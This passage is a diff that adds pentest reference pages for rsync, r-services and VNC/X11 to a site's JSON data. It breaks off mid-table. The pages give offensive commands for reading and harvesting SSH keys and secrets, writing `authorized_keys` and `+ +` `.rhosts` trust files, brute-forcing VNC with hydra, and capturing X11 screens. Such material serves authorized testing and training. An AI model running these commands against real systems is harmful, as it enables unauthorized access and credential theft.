@@ -12347,6 +12347,1184 @@
    "commandCount": 8
   },
   {
+   "slug": "rsync",
+   "title": "Rsync — Complete Command Reference",
+   "navTitle": "",
+   "icon": "🔄",
+   "sector": "network",
+   "group": "network",
+   "groupLabel": "Network Services",
+   "kind": "service",
+   "order": 160,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "rsync"
+   ],
+   "description": "Rsync is a file-synchronisation daemon that often runs with no authentication at all. A writable or world-readable module is a direct file-read primitive, and a module that maps to a home directory hands you `~/.ssh`. Find the module, list it, mirror it, and look for keys before you look for an exploit.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "rsync-detect-rsync",
+     "title": "Detect Rsync",
+     "rawTitle": "Detect Rsync",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "rsync-01",
+       "n": "01",
+       "title": "Probe TCP 873",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo nmap -sV -p873 <TARGET_IP>\nnc -nv <TARGET_IP> 873"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`873/tcp open`, the banner `@RSYNCD: 31.0`, and a version string.",
+        "decision": "the daemon answers → Step 02. Port filtered but 873 appears in a scan from the pivot → run it from there.",
+        "next": "Step 02.",
+        "mistake": "expecting the rsync daemon to speak the rsync protocol on the same port as an SSH tunnel. 873 is the daemon; `rsync` over SSH uses 22 and is a different path.",
+        "evidence": "the port state, banner, and daemon version."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rsync",
+       "tags": [
+        "rsync"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "rsync-anonymous-access",
+     "title": "Anonymous access",
+     "rawTitle": "Anonymous access",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "rsync-02",
+       "n": "02",
+       "title": "List the modules",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nc -nv <TARGET_IP> 873"
+        },
+        {
+         "lang": "text",
+         "code": "#list"
+        },
+        {
+         "lang": "bash",
+         "code": "rsync rsync://<TARGET_IP>/\nrsync -av --list-only rsync://<TARGET_IP>/<SHARE_NAME>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "module names such as `backup`, `home`, `webroot`, `dev`, and any comment that says `Anonymous`.",
+        "decision": "a module is listed → Step 03. Only the daemon banner returns → the module list is restricted; guess common names or move on.",
+        "next": "Step 03.",
+        "mistake": "closing the `nc` session before sending `#list`. The daemon waits for a line; type it and press Enter.",
+        "evidence": "the module list and the daemon greeting."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rsync",
+       "tags": [
+        "rsync"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "rsync-03",
+       "n": "03",
+       "title": "Mirror a readable module",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "rsync -av --list-only rsync://<TARGET_IP>/<SHARE_NAME>\nrsync -av rsync://<TARGET_IP>/<SHARE_NAME> ./loot_<SHARE_NAME>/\nrsync -av rsync://<TARGET_IP>/<SHARE_NAME>/ ./loot_<SHARE_NAME>/\nfind ./loot_<SHARE_NAME> -type f | head -50"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a completed mirror, SSH keys, `.env` files, database dumps, and build scripts.",
+        "decision": "content arrives → Step 04. `auth failed` → the module needs a credential; try the username/password form in Step 05.",
+        "next": "Step 04.",
+        "mistake": "omitting the trailing slash. `module` copies the directory itself; `module/` copies its contents, and the difference decides where your loot lands.",
+        "evidence": "the module name, file count, and the paths that matter."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rsync",
+       "tags": [
+        "rsync"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "rsync-04",
+       "n": "04",
+       "title": "Harvest keys and secrets",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "grep -RIniE \"password|passwd|secret|api[_-]?key|token\" ./loot_<SHARE_NAME>/\nfind ./loot_<SHARE_NAME> -name \"id_*\" -o -name \"*.pem\" -o -name \"*.key\"\ncat ./loot_<SHARE_NAME>/home/<USERNAME>/.ssh/id_rsa"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a private key, a plaintext credential, a CI token, or a config that names another host.",
+        "decision": "a key appears → Step 06 (or the SSH page). A credential appears → reuse it. Nothing useful → keep the mirror as evidence and move on.",
+        "next": "Step 06.",
+        "mistake": "copying a key without checking its permissions. Rsync preserves mode; `ssh` refuses a world-readable private key, so `chmod 600` the copy.",
+        "evidence": "the file path, the secret (redacted), and the source module."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rsync",
+       "tags": [
+        "rsync"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "rsync-exploit",
+     "title": "Exploit",
+     "rawTitle": "Exploit",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "rsync-05",
+       "n": "05",
+       "title": "Authenticate to a protected module",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "rsync -av <USERNAME>@<TARGET_IP>::<SHARE_NAME>/ ./loot_<SHARE_NAME>/\nrsync -av rsync://<USERNAME>@<TARGET_IP>/<SHARE_NAME>/ ./loot_<SHARE_NAME>/\nrsync -av --password-file=<FILE> rsync://<USERNAME>@<TARGET_IP>/<SHARE_NAME>/ ./loot_<SHARE_NAME>/"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "a username and password or a secrets file for the module. Rsync sends the password in a challenge-response, so a captured hash is not directly reusable as a plaintext.",
+        "lookFor": "a successful listing after authentication.",
+        "decision": "login works → Step 03 again with the credential. Denied → the module may accept only a specific source address; try from the pivot.",
+        "next": "Step 03.",
+        "mistake": "putting the password on the command line. Use `--password-file` so it does not land in shell history or process listings.",
+        "evidence": "the module, the account, and the successful listing."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rsync",
+       "tags": [
+        "rsync"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "rsync-06",
+       "n": "06",
+       "title": "Test write access and key injection",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ssh-keygen -t ed25519 -f ./rsync_key -N \"\"\nrsync -av ./rsync_key.pub rsync://<TARGET_IP>/<SHARE_NAME>/home/<USERNAME>/.ssh/authorized_keys\nssh -i ./rsync_key <USERNAME>@<TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "a writable module that maps to a user's home. This changes target state; confirm scope first.",
+        "lookFor": "the upload succeeds and SSH accepts the new key.",
+        "decision": "login works → you have a shell as that user. Upload denied → the module is read-only; use the harvested data instead.",
+        "next": "local enumeration.",
+        "mistake": "overwriting an existing `authorized_keys` and locking the owner out. Append instead, or back up the original first.",
+        "evidence": "the module path, the uploaded key fingerprint, and the SSH login."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rsync",
+       "tags": [
+        "rsync"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "rsync-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "873 open",
+         "Send `#list` (Step 02)",
+         "Assume authentication is required"
+        ],
+        [
+         "Module lists",
+         "Mirror it (Step 03)",
+         "Read one file and stop"
+        ],
+        [
+         "SSH key in the module",
+         "Test it over SSH (Step 04)",
+         "Copy it world-readable"
+        ],
+        [
+         "Module needs auth",
+         "Try known credentials (Step 05)",
+         "Brute-force without a lockout check"
+        ],
+        [
+         "Module is writable",
+         "Consider key injection (Step 06)",
+         "Overwrite an existing key file"
+        ],
+        [
+         "Read-only module",
+         "Harvest and reuse data",
+         "Force a write"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "rsync-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`@ERROR: Unknown module`",
+         "Wrong name or hidden list",
+         "Guess common module names"
+        ],
+        [
+         "`auth failed`",
+         "Module requires a user",
+         "Use `user@host::module`"
+        ],
+        [
+         "`connection refused`",
+         "Daemon bound to localhost",
+         "Tunnel or run from the pivot"
+        ],
+        [
+         "`Permission denied` on write",
+         "Module is read-only",
+         "Record read access and move on"
+        ],
+        [
+         "SSH rejects the key",
+         "Wrong permissions on the copy",
+         "`chmod 600` the private key"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "rsync-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The daemon banner and module list.",
+        "Every module mirrored, with file counts.",
+        "Paths to keys and secrets (redacted).",
+        "For write access: the uploaded file, its fingerprint, and the resulting login."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "rsync-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man rsync`, `man rsyncd.conf`.",
+        "Rsync project:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "rsync-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `rsync` client. No daemon was contacted, so every step is **Documented**. Module permissions and write access are configuration dependent; Step 06 is **Advanced** and state-changing."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 6,
+   "commandCount": 8
+  },
+  {
+   "slug": "r-services",
+   "title": "r-services — rlogin, rsh & rexec",
+   "navTitle": "",
+   "icon": "🖧",
+   "sector": "network",
+   "group": "network",
+   "groupLabel": "Network Services",
+   "kind": "service",
+   "order": 170,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "rservices"
+   ],
+   "description": "the Berkeley r-services (`rexec` 512, `rlogin` 513, `rsh` 514) authenticate with host trust instead of passwords. If a home directory trusts your address — or the wildcard `+ +` — you get a shell with no credential at all. They are rare on modern networks and common in legacy labs, so the whole page is about proving trust and then writing it.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "r-services-detect-r-services",
+     "title": "Detect r-services",
+     "rawTitle": "Detect r-services",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "r-services-01",
+       "n": "01",
+       "title": "Probe the three ports",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo nmap -sV -p512,513,514 <TARGET_IP>\nnmap -p512,513,514 --script banner <TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`512/tcp rexec`, `513/tcp login`, `514/tcp shell`, or an `rsh`/`rlogin` banner.",
+        "decision": "any of the three answers → Step 02. Only 514/udp responds → that is syslog, not rsh; ignore it.",
+        "next": "Step 02.",
+        "mistake": "scanning 514/udp and reporting \"rsh open\". rsh is TCP 514; UDP 514 is syslog and is unrelated.",
+        "evidence": "the port states and the service banners."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rservices",
+       "tags": [
+        "rservices"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "r-services-anonymous-access",
+     "title": "Anonymous access",
+     "rawTitle": "Anonymous access",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "r-services-02",
+       "n": "02",
+       "title": "Read the banner",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nc -nv <TARGET_IP> 513\nnc -nv <TARGET_IP> 512"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a login prompt on 513 or an error that still proves the daemon is listening.",
+        "decision": "the daemon answers → Step 03. Connection refused → the service is filtered or disabled.",
+        "next": "Step 03.",
+        "mistake": "expecting a version banner like SSH. r-services often send nothing until you type, so the TCP connect itself is the signal.",
+        "evidence": "the port, the prompt, and the daemon response."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rservices",
+       "tags": [
+        "rservices"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "r-services-03",
+       "n": "03",
+       "title": "Test host trust with rlogin",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "rlogin <TARGET_IP> -l <USERNAME>\nrlogin <TARGET_IP> -l root\nid"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "`rlogin` is not installed on the audit host (`sudo apt install rsh-client`).",
+        "lookFor": "a shell prompt without a password prompt.",
+        "decision": "a shell opens → Step 05. `Permission denied` → your host is not trusted; try `rsh` in Step 04 and then the write path in Step 05.",
+        "next": "Step 04 or Step 05.",
+        "mistake": "assuming a password prompt means the service is patched. rlogin falls back to a password; host trust is a separate check.",
+        "evidence": "the login command, the prompt, and `id`."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rservices",
+       "tags": [
+        "rservices"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "r-services-04",
+       "n": "04",
+       "title": "Try rsh and rexec",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "rsh <TARGET_IP> -l <USERNAME> id\nrsh <TARGET_IP> -l <USERNAME> \"cat /etc/passwd\"\nrexec <TARGET_IP> -l <USERNAME> -p '<PASSWORD>' id\nrcp <FILE> <USERNAME>@<TARGET_IP>:/tmp/<FILE>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "`rsh` and `rexec` are not installed on the audit host (`sudo apt install rsh-client`).",
+        "lookFor": "command output without a password, or a rexec prompt that accepts the credential.",
+        "decision": "command execution works → Step 05. Trust denied → Step 06. rexec accepts a password → reuse it elsewhere.",
+        "next": "Step 05 or Step 06.",
+        "mistake": "quoting the remote command incorrectly. `rsh` passes the rest of the line to the remote shell; quote anything with spaces or pipes.",
+        "evidence": "the command, its output, and the account it ran as."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rservices",
+       "tags": [
+        "rservices"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "r-services-enumerate",
+     "title": "Enumerate",
+     "rawTitle": "Enumerate",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "r-services-05",
+       "n": "05",
+       "title": "List logged-in users",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "rusers -al <TARGET_IP>\nrwho"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "`rusers` and `rwho` are not installed on the audit host (`sudo apt install rwho`).",
+        "lookFor": "usernames, terminal lines, login times, and idle time.",
+        "decision": "a real username appears → go back to Step 03 with that name. `rwho` returns nothing → it is broadcast-based; it only works on the local segment, not across a router.",
+        "next": "Step 03.",
+        "mistake": "running `rwho` across a pivot. It relies on broadcast and will not cross a routed boundary.",
+        "evidence": "the user list with login times."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rservices",
+       "tags": [
+        "rservices"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "r-services-exploit",
+     "title": "Exploit",
+     "rawTitle": "Exploit",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "r-services-06",
+       "n": "06",
+       "title": "Write a trust file",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "mount -t nfs <TARGET_IP>:/home /mnt/nfs -o nolock\nls -la /mnt/nfs/<USERNAME>\necho \"+ +\" > /mnt/nfs/<USERNAME>/.rhosts\nchmod 644 /mnt/nfs/<USERNAME>/.rhosts\nrlogin <TARGET_IP> -l <USERNAME>"
+        },
+        {
+         "lang": "bash",
+         "code": "rsync -av .rhosts rsync://<TARGET_IP>/<SHARE_NAME>/home/<USERNAME>/.rhosts"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "a writable path to a home directory — an exported NFS share, a writable rsync module, or an existing shell as another user. This changes target state; confirm scope first.",
+        "lookFor": "`.rhosts` written with `+ +` and a passwordless `rlogin` afterwards.",
+        "decision": "login works → capture proof, then remove the file. Write denied → the home is read-only; harvest its contents instead.",
+        "next": "evidence capture and cleanup.",
+        "mistake": "leaving `+ +` behind. It grants every host on the network passwordless access to that account; remove it as soon as proof is captured.",
+        "evidence": "the write command, the file content, the login, and the cleanup."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "rservices",
+       "tags": [
+        "rservices"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "r-services-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "512–514/tcp open",
+         "Read the banner (Step 02)",
+         "Confuse 514/udp with rsh"
+        ],
+        [
+         "`rlogin` gives a shell",
+         "Enumerate as that user (Step 05)",
+         "Stop at `id`"
+        ],
+        [
+         "Trust denied",
+         "Try `rsh`/`rexec` (Step 04)",
+         "Assume the service is dead"
+        ],
+        [
+         "A home is writable",
+         "Write `.rhosts` (Step 06)",
+         "Leave `+ +` behind"
+        ],
+        [
+         "`rusers` lists a user",
+         "Retry `rlogin` as that name",
+         "Run `rwho` across a router"
+        ],
+        [
+         "rexec accepts a password",
+         "Reuse the credential",
+         "Ignore it as legacy"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "r-services-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`Permission denied`",
+         "Host not in `.rhosts`",
+         "Use `rsh`, then the write path"
+        ],
+        [
+         "`Connection refused`",
+         "Daemon disabled",
+         "Confirm from the pivot"
+        ],
+        [
+         "`rlogin: command not found`",
+         "Client not installed",
+         "`sudo apt install rsh-client`"
+        ],
+        [
+         "`rwho` returns nothing",
+         "Broadcast does not cross routers",
+         "Run on the local segment"
+        ],
+        [
+         "Login loops or hangs",
+         "Reverse DNS or PAM issue",
+         "Try the numeric IP and `-l`"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "r-services-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The open ports and their banners.",
+        "The trust test and the account it authenticated.",
+        "The `.rhosts` content and where it was written.",
+        "The `id` output from the remote shell.",
+        "The cleanup that removed the trust file."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "r-services-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man rlogin`, `man rsh`, `man rexec`.",
+        "MIT Kerberos r-services history:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "r-services-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes. `rlogin`, `rsh`, `rexec`, `rwho` and `rusers` are not installed on the audit host, so every step that uses them is **Documented** and environment dependent. No target was contacted. Step 06 is **Advanced**, state-changing, and must be reversed."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 6,
+   "commandCount": 7
+  },
+  {
+   "slug": "vnc-x11",
+   "title": "VNC & X11 — Complete Command Reference",
+   "navTitle": "",
+   "icon": "🖼️",
+   "sector": "network",
+   "group": "network",
+   "groupLabel": "Network Services",
+   "kind": "service",
+   "order": 180,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "vnc",
+    "x11"
+   ],
+   "description": "VNC and X11 are the graphical remote-access services: VNC on 5900+ and X11 on 6000+. VNC sometimes has no password and sometimes accepts an eight-character one you can crack; X11 with `xhost +` needs no authentication at all and lets you query and screenshot the desktop. Both are quick wins when a scan shows them, and both are easy to miss because they live on high ports.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "vnc-x11-detect-vnc-and-x11",
+     "title": "Detect VNC and X11",
+     "rawTitle": "Detect VNC and X11",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "vnc-x11-01",
+       "n": "01",
+       "title": "Scan the display ports",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo nmap -sV -p5900-5903,6000-6003 <TARGET_IP>\nnmap -p5900 --script vnc-info <TARGET_IP>\nnmap -p6000 --script x11-access <TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`5900/tcp open` with `RFB`, `6000/tcp open` with `X11`, and the security types reported by `vnc-info`.",
+        "decision": "VNC answers → Step 02. X11 answers → Step 06. Both → do VNC first, it is usually quicker to prove.",
+        "next": "Step 02 or Step 06.",
+        "mistake": "scanning only 5900/6000. Each extra display adds one to both ranges (5901/6001 for `:1`), so scan a small block.",
+        "evidence": "the open ports, service names, and protocol versions."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "x11",
+       "tags": [
+        "x11"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "vnc-x11-anonymous-access",
+     "title": "Anonymous access",
+     "rawTitle": "Anonymous access",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "vnc-x11-02",
+       "n": "02",
+       "title": "Read the VNC security type",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nmap -p5900 --script vnc-info <TARGET_IP>\nnc -nv <TARGET_IP> 5900"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`RFB 003.008`, then the security types; `None (1)` means no authentication.",
+        "decision": "`None` → Step 03. `VNC Authentication (2)` → Step 04. `Tight`/`RealVNC` with a banner → Step 05.",
+        "next": "Step 03, Step 04, or Step 05.",
+        "mistake": "treating the `RFB` banner as proof of access. The banner only proves the port is VNC; the security type decides whether you can get in.",
+        "evidence": "the banner and the security-type list."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vnc",
+       "tags": [
+        "vnc"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "vnc-x11-03",
+       "n": "03",
+       "title": "Connect without a password",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "vncviewer <TARGET_IP>:5900\nvncviewer <TARGET_IP>:0"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a desktop with no password prompt.",
+        "decision": "desktop appears → Step 07. Prompt appears → go to Step 04. Connection closes immediately → the server rejected your client version; try `-encodings` or another viewer.",
+        "next": "Step 07.",
+        "mistake": "confusing `:5900` with display `:0`. `vncviewer <IP>:5900` and `vncviewer <IP>:0` reach the same display; `:5901` is the next one.",
+        "evidence": "a screenshot of the desktop and the host identity."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vnc",
+       "tags": [
+        "vnc"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "vnc-x11-enumerate",
+     "title": "Enumerate",
+     "rawTitle": "Enumerate",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "vnc-x11-04",
+       "n": "04",
+       "title": "Brute-force the VNC password",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "hydra -P <WORDLIST> <TARGET_IP> vnc\nhydra -P <WORDLIST> -s 5900 <TARGET_IP> vnc\nhydra -P <WORDLIST> -s 5901 <TARGET_IP> vnc\nvncviewer <TARGET_IP>:5900"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "VNC authentication is enabled and the target is not protected by a lockout you have not read. VNC passwords are truncated to eight characters, so a long wordlist is wasted effort.",
+        "lookFor": "a `[5900][vnc] host:... password:...` line from hydra.",
+        "decision": "a password is found → connect with Step 03. No hit → the password is not in the list; try a targeted list from the organisation.",
+        "next": "Step 03.",
+        "mistake": "using a password longer than eight characters in the list. VNC compares only the first eight, so `Password123` and `Password456` are the same guess.",
+        "evidence": "the hydra output and the successful connection."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vnc",
+       "tags": [
+        "vnc"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "vnc-x11-05",
+       "n": "05",
+       "title": "Check the RealVNC bypass",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nmap -p5900 --script realvnc-auth-bypass <TARGET_IP>\nvncviewer <TARGET_IP>:5900"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`VULNERABLE` from the script and a desktop without a password.",
+        "decision": "vulnerable and the viewer connects → Step 07. Not vulnerable → return to Step 04 or move on.",
+        "next": "Step 07.",
+        "mistake": "firing this at every VNC server. The bypass is specific to old RealVNC builds; confirm the product and version first.",
+        "evidence": "the script result and the desktop screenshot."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vnc",
+       "tags": [
+        "vnc"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "vnc-x11-06",
+       "n": "06",
+       "title": "Query X11 without authentication",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nmap -p6000 --script x11-access <TARGET_IP>\nxdpyinfo -display <TARGET_IP>:0\nxwininfo -root -display <TARGET_IP>:0"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`X server allows access` from nmap and a long `xdpyinfo` capability dump.",
+        "decision": "`xdpyinfo` returns → Step 07. `unable to open display` → X11 requires a cookie; the port is open but access is denied.",
+        "next": "Step 07.",
+        "mistake": "using display `:6000`. The TCP port is 6000 but the display name is `:0`; `xdpyinfo -display <IP>:6000` is wrong.",
+        "evidence": "the nmap access result and the `xdpyinfo` output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "x11",
+       "tags": [
+        "x11"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "vnc-x11-07",
+       "n": "07",
+       "title": "Capture the screen and enumerate",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "xwd -root -display <TARGET_IP>:0 -out screen.xwd\nxwininfo -root -display <TARGET_IP>:0"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a non-empty `screen.xwd`, a desktop with a logged-in user, open terminals, or a password manager.",
+        "decision": "the screenshot shows a session → capture it as proof and look for credentials on screen. If VNC gave a shell-capable desktop, enumerate locally.",
+        "next": "local enumeration from the desktop.",
+        "mistake": "treating the screenshot as a shell. It is proof of access; to act, use the VNC session or the X11 keyboard path if the tooling supports it.",
+        "evidence": "the screenshot file, the `xwininfo` tree, and what it proves."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "x11",
+       "tags": [
+        "x11"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "vnc-x11-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "5900 open",
+         "Read the security type (Step 02)",
+         "Assume a password"
+        ],
+        [
+         "Security type `None`",
+         "Connect (Step 03)",
+         "Brute-force an open server"
+        ],
+        [
+         "VNC auth enabled",
+         "Crack with hydra (Step 04)",
+         "Use >8-character guesses"
+        ],
+        [
+         "Old RealVNC",
+         "Check the bypass (Step 05)",
+         "Try it on every version"
+        ],
+        [
+         "6000 open",
+         "Test X11 access (Step 06)",
